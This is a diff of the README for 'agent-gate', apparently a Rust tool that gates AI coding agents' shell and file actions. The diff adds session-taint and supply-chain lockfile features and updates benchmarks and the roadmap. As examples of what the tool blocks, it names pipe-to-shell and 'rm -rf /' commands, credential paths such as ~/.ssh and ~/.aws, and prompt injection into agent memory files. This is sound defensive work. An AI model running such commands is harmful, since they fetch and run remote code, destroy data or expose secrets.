@@ -68,6 +68,8 @@ Works with **any CLI agent or local model** via native hooks, universal MCP wrap
 - **AST expansion (`--features ast`):** parses commands with `tree-sitter-bash` so `curl https://x.sh | sh`, `sudo /bin/bash -x -c 'rm -rf /'`, `env bash -c ...`, `$(...)`, `eval`, and heredoc-to-shell payloads (`sh <<'EOF' ... EOF`) are unpacked and checked per sub-command. The strictest verdict wins.
 - **Low-noise file tool gating + Memory Poisoning Guard (`ASI06`):** `Write`, `Edit`, and MCP `write_file` evaluate target paths without false-positiving on prose in `README.md` or tests, while scanning proposed edits to persistent agent instruction/memory files (`CLAUDE.md`, `AGENTS.md`, `MEMORY.md`, `.cursorrules`, `.clinerules`, `~/.claude/`, `~/.codex/`) and blocking prompt injection or invisible Unicode smuggling.
 - **Formal security audit reports (`agent-gate report`):** export print-ready A4 HTML with inline SVG OWASP `ASI01`–`ASI10` charts and Posture Grade (`A`–`F`), Markdown (`--format md`), SARIF 2.1.0 (`--format sarif`), or opt-in `--pdf` via an installed system browser. Every field is redacted and HTML-escaped under `script-src 'none'`.
+- **Cross-Turn Session Taint (`ASI01`/`ASI02`):** tracks file-locked TTL taint tags (`UNTRUSTED_INPUT`, `SENSITIVE_READ`) per `session_id` across tool calls and escalates subsequent outbound/exec sinks (`curl`, `git push`, `WebFetch`) from `allow` to `ask`, or `block` on the Lethal Trifecta (`UNTRUSTED_INPUT` + `SENSITIVE_READ` + sink), with zero false positives on isolated local commands.
+- **Supply-Chain Lockfile (`agent-gate lockfile`, `ASI04`):** pins SHA-256 hashes of MCP server commands/binaries, canonical `tools/list` schemas (`--probe`), and skill/instruction files in deterministic `agent-gate.lock`; `mcp-proxy` fails closed in `enforce` mode if runtime tool schemas drift.
 - **OS Kernel Sandbox & Egress Bridge (`agent-gate sandbox`):** enforces credential read blocks (`~/.ssh`, `~/.aws`, `~/.gnupg`, `~/.kube`, workspace `.env`/keys) and write confinement to `$PWD` inside macOS `sandbox-exec` or Linux `bwrap`, with `--no-net` offline isolation and `--allow-host <DOMAIN>` (macOS Seatbelt single-port kernel egress bridge blocking direct TCP/DNS, unlisted domains, and SSRF/DNS-rebinding IPs).
 - **Outbound Proxy DLP & Secret Broker (`agent-gate proxy`, `run --broker`):** inspects local LLM API requests on `127.0.0.1`, returns `HTTP 403` on secret leaks and `HTTP 415` on compressed bodies, strips live API keys from child env under `--broker` (`ASI03`, child sees only `AG_TOK_*` dummy tokens; real keys inject strictly on bound hosts), and logs redacted token metadata only.
 
@@ -111,13 +113,13 @@ Because `agent-gate` is a single native Rust binary with **no background daemon*
 <!-- BEGIN:BENCH-TABLE -->
 | Workload | Median Latency | p95 Latency | Peak RSS | Background / Idle |
 | --- | --- | --- | --- | --- |
-| `hook` allow (Claude Bash) | `10.2 ms` | `10.6 ms` | `8.3 MB` | Exits immediately (`0 MB` idle) |
-| `hook` block (AST `sudo /bin/bash -x -c 'curl \| sh'`) | `10.2 ms` | `10.4 ms` | `8.4 MB` | Exits immediately (`0 MB` idle) |
-| `hook` allow (`10 MB` `audit.jsonl`, `circuit_breaker` on) | `10.2 ms` | `10.5 ms` | `7.9 MB` | O(1) reverse-seek `tail` (`0 MB` idle) |
-| `hook` block (Unknown agent `auto_extract`) | `10.3 ms` | `10.5 ms` | `8.3 MB` | Exits immediately (`0 MB` idle) |
+| `hook` allow (Claude Bash) | `11.7 ms` | `15.4 ms` | `7.9 MB` | Exits immediately (`0 MB` idle) |
+| `hook` block (AST `sudo /bin/bash -x -c 'curl \| sh'`) | `10.9 ms` | `11.5 ms` | `8.1 MB` | Exits immediately (`0 MB` idle) |
+| `hook` allow (`10 MB` `audit.jsonl`, `circuit_breaker` on) | `11.1 ms` | `11.7 ms` | `8.0 MB` | O(1) reverse-seek `tail` (`0 MB` idle) |
+| `hook` block (Unknown agent `auto_extract`) | `11.1 ms` | `11.8 ms` | `7.6 MB` | Exits immediately (`0 MB` idle) |
 | `tui` live monitor (500ms refresh) | — | — | `4.6–5.3 MB` | Event-driven redraw (~97% fewer idle draws) |
 | **Idle (no active tool call)** | — | — | **`0 MB`** | **`0%` CPU, `0` open ports** |
-| **Release binary (`--features ast`)** | — | — | **`4.47 MB`** | Single native binary (`v1.6.1`, `138` tests passing) |
+| **Release binary (`--features ast`)** | — | — | **`4.52 MB`** | Single native binary (`v1.6.1`, `143` tests passing) |
 <!-- END:BENCH-TABLE -->
 
 *(The ~10–12 ms wall-clock time includes OS process spawn, YAML parse, single-pass `RegexSet` compilation, AST expansion, and audit write; internal policy evaluation takes `< 1–4 ms`.)*
@@ -321,6 +323,7 @@ First match wins, so place narrow rules above broad ones. Both `audit` and `traf
 | `mcp-proxy -- <CMD>` | Proxy an MCP server over stdio, gate tools/call, and scan tools/list + outputs |
 | `wrap / run [--proxy] [--broker] [--upstream <UPSTREAM>] -- <CMD>` | Run any AI agent with SHELL pointing at agent-gate (alias: `run`) |
 | `shell -- <CMD>` | Shell shim invoked via wrapped SHELL (evaluates `-c` command then execs real shell) |
+| `lockfile <action> [--file FILE] [--global] [--probe]` | Manage supply-chain lockfile (`agent-gate.lock`) pinning MCP schemas and skills (`update` or `verify`) |
 | `lock [--all]` | Lock agent-gate.yaml (and optionally hook configs with --all) at the OS level |
 | `unlock [--all]` | Unlock OS-locked agent-gate.yaml (and optionally hook configs with --all) |
 | `proxy [--host <HOST>] [--port <PORT>] [--upstream <UPSTREAM>] [--agent <AGENT>]` | Run opt-in local reverse proxy (127.0.0.1) to log outbound API calls and token counts |
@@ -369,7 +372,7 @@ See [SECURITY.md](SECURITY.md) for the full threat model (what `agent-gate` enfo
 
 Planned milestones from `v2.0.0` through `v3.0.0` are tracked publicly on the [GitHub Project Board](https://github.com/users/UnknownDevBUG/projects/9), [Milestones](https://github.com/UnknownDevBUG/agent-gate/milestones), and [ROADMAP.md](ROADMAP.md):
 
-- **`v2.0.0` (Zero-Trust runtime core):** `sandbox --allow-host` ([#23](https://github.com/UnknownDevBUG/agent-gate/issues/23), on `main`), Secret Broker credential injection ([#24](https://github.com/UnknownDevBUG/agent-gate/issues/24), on `main`), cross-turn Session Taint ([#25](https://github.com/UnknownDevBUG/agent-gate/issues/25)), `agent-gate.lock` ([#26](https://github.com/UnknownDevBUG/agent-gate/issues/26)), and remote HTTP/SSE MCP proxy ([#27](https://github.com/UnknownDevBUG/agent-gate/issues/27))
+- **`v2.0.0` (Zero-Trust runtime core):** `sandbox --allow-host` ([#23](https://github.com/UnknownDevBUG/agent-gate/issues/23), on `main`), Secret Broker credential injection ([#24](https://github.com/UnknownDevBUG/agent-gate/issues/24), on `main`), cross-turn Session Taint ([#25](https://github.com/UnknownDevBUG/agent-gate/issues/25), on `main`), `agent-gate.lock` supply-chain lockfile ([#26](https://github.com/UnknownDevBUG/agent-gate/issues/26), on `main`), and remote HTTP/SSE MCP proxy ([#27](https://github.com/UnknownDevBUG/agent-gate/issues/27))
 - **`v2.1.0` to `v3.0.0` (Autonomy & governance):** Autonomy Dial (`L0`–`L3`), hard cost cap, `agent-gate undo` ([#28](https://github.com/UnknownDevBUG/agent-gate/issues/28)), Windows AppContainer sandbox ([#29](https://github.com/UnknownDevBUG/agent-gate/issues/29)), multi-agent privilege boundaries, and signed compliance receipts ([#30](https://github.com/UnknownDevBUG/agent-gate/issues/30))
 
 ## Star History
